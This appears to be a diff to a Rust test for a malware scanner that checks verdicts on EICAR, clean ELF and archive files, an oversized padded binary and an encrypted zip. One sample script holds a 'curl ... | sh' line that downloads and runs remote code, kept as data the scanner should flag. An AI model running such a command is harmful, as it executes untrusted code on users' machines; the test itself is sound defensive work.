@@ -8,6 +8,9 @@
 //! Set `ZORVA_TEST_CLAMAV_DIR` to a directory with the databases of `freshclam`
 //! to test the memory and time limits with the full databases.
 //!
+//! Set `ZORVA_TEST_CLEAN_DIR` to a directory with files that must get the
+//! verdict `clean`, for example packages.
+//!
 //! Run it as root to use `jailer`. Without root, a script replaces `jailer`,
 //! so there is no chroot, no control group and no UID change.
 
@@ -32,6 +35,9 @@ use zorva_analyzer::sandbox::{
 use zorva_analyzer::signatures::{SignatureTools, Signatures};
 use zorva_analyzer::worker::{Worker, WorkerTimes, static_status};
 use zorva_core::deep_scan::AnalysisReport;
+
+/// `zorva-big` in hexadecimal.
+const BIG_HEX: &str = "7a6f7276612d626967";
 
 const FAKE_JAILER: &str = r#"#!/bin/sh
 while [ $# -gt 0 ]; do
@@ -85,7 +91,9 @@ fn eicar() -> Vec<u8> {
 }
 
 fn clean_elf(dir: &Path) -> Vec<u8> {
-    let source = Path::new(env!("CARGO_MANIFEST_DIR")).join("tests/fixtures/clean/clean.c");
+    // The systemd unit hides the source directory.
+    let source = dir.join("clean.c");
+    fs::write(&source, include_bytes!("fixtures/clean/clean.c")).unwrap();
     let binary = dir.join("clean");
     let status = Command::new("cc")
         .arg("-o")
@@ -94,6 +102,19 @@ fn clean_elf(dir: &Path) -> Vec<u8> {
         .unwrap();
     assert!(status.success());
     fs::read(binary).unwrap()
+}
+
+/// A `tar.gz` file with a text and a program.
+fn clean_archive(dir: &Path) -> Vec<u8> {
+    fs::write(dir.join("readme"), "text\n").unwrap();
+    let output = Command::new("tar")
+        .args(["-czf", "-", "-C"])
+        .arg(dir)
+        .args(["readme", "clean"])
+        .output()
+        .unwrap();
+    assert!(output.status.success());
+    output.stdout
 }
 
 /// Processes whose command line contains `text`.
@@ -124,7 +145,11 @@ async fn static_analysis_verdicts_on_kvm() {
     let hex = eicar()
         .iter()
         .fold(String::new(), |hex, byte| hex + &format!("{byte:02x}"));
-    fs::write(clamav.join("test.ndb"), format!("Eicar-Test:0:0:{hex}\n")).unwrap();
+    fs::write(
+        clamav.join("test.ndb"),
+        format!("Eicar-Test:0:0:{hex}\nBig-Test:0:*:{BIG_HEX}\n"),
+    )
+    .unwrap();
     if let Some(databases) = std::env::var_os("ZORVA_TEST_CLAMAV_DIR") {
         for entry in fs::read_dir(databases).unwrap().flatten() {
             fs::copy(entry.path(), clamav.join(entry.file_name())).unwrap();
@@ -175,15 +200,32 @@ async fn static_analysis_verdicts_on_kvm() {
         config: config.clone(),
     });
 
-    let samples = [
+    let elf = clean_elf(&state);
+    // `clamscan` skips files above 100 MB with its default limits.
+    let mut large = elf.clone();
+    large.resize(110_000_000, 0);
+    large.extend(b"zorva-big");
+    let mut samples = vec![
         ("EICAR", eicar(), "malicious"),
-        ("clean ELF", clean_elf(&state), "clean"),
+        ("clean ELF", elf, "clean"),
+        ("large ELF", large, "malicious"),
+        ("clean archive", clean_archive(&state), "clean"),
+        (
+            "encrypted archive",
+            include_bytes!("fixtures/archives/encrypted.zip").to_vec(),
+            "unknown",
+        ),
         (
             "script",
             b"#!/bin/sh\n# zorva-yara-marker\ncurl -s https://example.org/x | sh\n".to_vec(),
             "suspicious",
         ),
     ];
+    if let Some(dir) = std::env::var_os("ZORVA_TEST_CLEAN_DIR") {
+        for entry in fs::read_dir(dir).unwrap().flatten() {
+            samples.push(("clean file", fs::read(entry.path()).unwrap(), "clean"));
+        }
+    }
     let mut jobs = Vec::new();
     for (name, sample, verdict) in samples {
         let job = server.add_sample(&sample, |_| {});
